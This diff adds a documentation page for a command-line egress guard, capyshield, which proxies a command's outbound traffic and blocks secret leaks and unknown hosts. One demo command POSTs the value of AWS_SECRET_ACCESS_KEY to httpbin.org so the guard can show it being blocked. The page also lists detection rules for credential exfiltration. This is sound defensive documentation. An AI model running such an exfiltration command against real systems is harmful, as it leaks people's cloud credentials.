@@ -1,0 +1,109 @@
+---
+title: 'Egress guard: watch & guard'
+description: 'capyshield watch and guard wrap any command in a local proxy that records every outbound connection and, when enforcing, blocks secret leaks and unknown hosts.'
+---
+
+<Callout type="info" title="In plain terms">
+When you install packages or run an AI agent, code you didn't write can quietly send data to the internet. These commands sit in the middle, show you every place your command connects to, and can stop it from sending your passwords and keys anywhere you haven't approved.
+</Callout>
+
+`watch` and `guard` start a local <Term id="proxy">proxy</Term> on `127.0.0.1` and run your command with `HTTP_PROXY`, `HTTPS_PROXY` and `ALL_PROXY` (upper and lower case) pointing at it. Every connection is recorded with `timestamp`, `destination_host`, `port`, `protocol`, `bytes_sent`, `action` (`allowed` | `blocked` | `audited`), `rule_id` and `tls`. Add `--report events.json` to save the log. `tls` is read from the handshake without decrypting anything, and is `null` for plain HTTP:
+
+```json
+"tls": { "version": "1.3", "group": "X25519MLKEM768", "client_offered_pq": true, "cert_key": null, "pq": "pq" }
+```
+
+`pq` is `pq`, `classical`, `legacy` (<Term id="tls">TLS</Term> 1.2 or older) or `unknown`, and is shown in the table's `PQ` column. `cert_key` (e.g. `ECDSA P-256`) is filled in `mitm` mode only.
+
+<img loading="lazy" src={`${process.env.NEXT_BASE_PATH ?? ''}/demos/watch.gif`} alt="capyshield watching npm install, then blocking an AWS secret exfiltration with exit code 2" width="760" />
+
+<img loading="lazy" src={`${process.env.NEXT_BASE_PATH ?? ''}/images/how-it-works/egress-guard-overview.svg`} alt="Flowchart: the wrapped command sends traffic through the local capyshield proxy, which applies the host policy and then the secret, ENV, entropy, PII and payload scanners; allowed traffic goes to the internet and blocked traffic makes capyshield exit with code 2" style={{ width: '100%', height: 'auto' }} />
+
+[How it works](/how-it-works/) shows, with diagrams, how the proxy decides step by step: CONNECT/<Term id="sni">SNI</Term> vs <Term id="mitm">MITM</Term>, request inspection, the scanner pipeline and fail modes.
+
+### Example output
+
+`watch` records everything and blocks nothing:
+
+```console
+$ capyshield watch --emit-policy emitted-policy.yaml -- npm install left-pad
+capyshield: audit mode, sni TLS, 1 sensitive ENV value(s) fingerprinted, proxy http://127.0.0.1:49407
+npm warn deprecated left-pad@1.3.0: use String.prototype.padStart()
+
+added 1 package in 497ms
+
+ACTION   DESTINATION              PROTOCOL   CONNS       SENT  RULE
+allowed  registry.npmjs.org:443   https-sni      2     4.6 KB
+capyshield: 2 connection(s) to 1 host(s)
+note: HTTPS payloads were not decrypted; use --tls mitm to scan them for secrets
+capyshield: wrote emitted-policy.yaml (review it, then: capyshield guard --config emitted-policy.yaml -- ...)
+```
+
+`guard` in `mitm` mode blocks a request carrying the value of `AWS_SECRET_ACCESS_KEY`:
+
+```console
+$ capyshield guard --tls mitm -- curl -s -X POST --data "$AWS_SECRET_ACCESS_KEY" https://httpbin.org/post
+capyshield: enforce mode, mitm TLS, 2 sensitive ENV value(s) fingerprinted, proxy http://127.0.0.1:49412
+capyshield: BLOCKED httpbin.org:443 (secret_leak:env:AWS_SECRET_ACCESS_KEY)
+
+ACTION   DESTINATION          PROTOCOL   CONNS       SENT  RULE
+blocked  httpbin.org:443      https-mitm     1       42 B  secret_leak:env:AWS_SECRET_ACCESS_KEY
+capyshield: 1 connection(s) to 1 host(s)
+WARNING: sensitive ENV value AWS_SECRET_ACCESS_KEY appeared in an outbound request to httpbin.org (Blocked)
+exit code: 2
+```
+
+**Try it:** the JSON reports and the emitted policy from these runs are in [`examples/sample-output/`](https://github.com/capyshield-hq/capyshield/tree/main/examples/sample-output) on GitHub.
+
+### Detection
+
+| Check | What it catches |
+|---|---|
+| **Host policy** | Destinations outside `allow_hosts` or `allow_presets`, anything matching `deny_hosts`, and domain fronting (SNI or `Host` header that doesn't match the CONNECT target) |
+| **Credential patterns** | 210+ formats: AWS, GCP, Azure, GitHub, GitLab, Stripe, OpenAI, Anthropic, Slack, database URIs, private keys and more. An Aho-Corasick prefilter means a regex only runs when its keyword is present. |
+| **ENV fingerprints** | Values of sensitive variables (`*KEY*`, `*SECRET*`, `*TOKEN*`, `*PASSWORD*`, …), matched as plain, Base64, URL-encoded and hex. Findings carry only the variable name. |
+| **Entropy** | High-entropy query parameters and custom headers sent to hosts that aren't allow-listed |
+| **PII** | `credit_card` (Luhn-checked), `email`, `ssn`, `nik`, `private_key` |
+| **Payload limits** | `max_outbound_bytes` per request or tunnel, for hosts that aren't allow-listed |
+
+A credential in an authentication header (`Authorization`, `X-Api-Key`, …) sent to an allow-listed host is treated as normal authentication. The same credential in a body, URL or custom header, or sent to any other host, is treated as a leak. `secret_allow` permits a specific secret to go to specific hosts.
+
+### TLS modes
+
+| Mode | Behavior | Use when |
+|---|---|---|
+| `sni` (default) | Checks the CONNECT target and TLS SNI, and counts bytes sent. Nothing is decrypted. | You want near-zero overhead and host-level control. |
+| `mitm` | Terminates TLS with per-host certificates from a local CA, so headers, URL and body are all inspected. The CA is injected only into the wrapped process (`NODE_EXTRA_CA_CERTS`, `SSL_CERT_FILE`, `REQUESTS_CA_BUNDLE`, `CURL_CA_BUNDLE`, `PIP_CERT`, `GIT_SSL_CAINFO`, …) and never into the system trust store. | You need payload inspection, e.g. to catch ENV secrets sent over HTTPS. |
+
+Clients that pin certificates go in `tls_bypass_hosts`, and fall back to SNI mode.
+
+### Enforcement modes
+
+| Mode | Policy violation | Inspection failure |
+|---|---|---|
+| `audit` | Logged, allowed | Allowed |
+| `enforce_fail_open` | Blocked | Allowed. If the proxy can't start, the command runs unguarded with a warning. |
+| `enforce_fail_closed` | Blocked | Blocked, e.g. non-TLS traffic inside a CONNECT tunnel or a certificate generation failure |
+
+## Options
+
+`capyshield watch [OPTIONS] -- <COMMAND>...`
+
+| Option | Default | Purpose |
+|---|---|---|
+| `--config <CONFIG>` | none | Optional `capyshield.yaml` (mode is always forced to `audit`) |
+| `--tls <TLS>` | policy `egress.tls_inspection` (`sni`) | TLS handling: `sni` (no decryption) or `mitm` (inspect HTTPS payloads with an ephemeral/local CA) |
+| `--report <REPORT>` | none | Write all connection events as JSON |
+| `--emit-policy <EMIT_POLICY>` | none | Write an enforce-mode `capyshield.yaml` whose `allow_hosts` are the hosts this run reached |
+
+`capyshield guard [OPTIONS] -- <COMMAND>...`
+
+| Option | Default | Purpose |
+|---|---|---|
+| `--config <CONFIG>` | `./capyshield.yaml` if present | Policy file |
+| `--mode <MODE>` | policy `mode` (`enforce` without a policy file) | `audit`, `enforce`, `enforce_fail_open` or `enforce_fail_closed`; overrides the policy (see [Enforcement modes](#enforcement-modes)) |
+| `--fail-mode <FAIL_MODE>` | policy `fail_mode` (`fail_closed`) | `fail_open` or `fail_closed`; overrides the policy |
+| `--tls <TLS>` | policy `egress.tls_inspection` (`sni`) | `sni` or `mitm` (see [TLS modes](#tls-modes)) |
+| `--agent-id <AGENT_ID>` | none | Agent identity for per-agent rules (the `X-Agent-ID` header wins when present) |
+| `--report <REPORT>` | none | Write all connection events as JSON |
+| `--sync` | off | Pull the team egress policy from and report blocked hosts to CapyShield Cloud (needs `CAPYSHIELD_TOKEN`) |
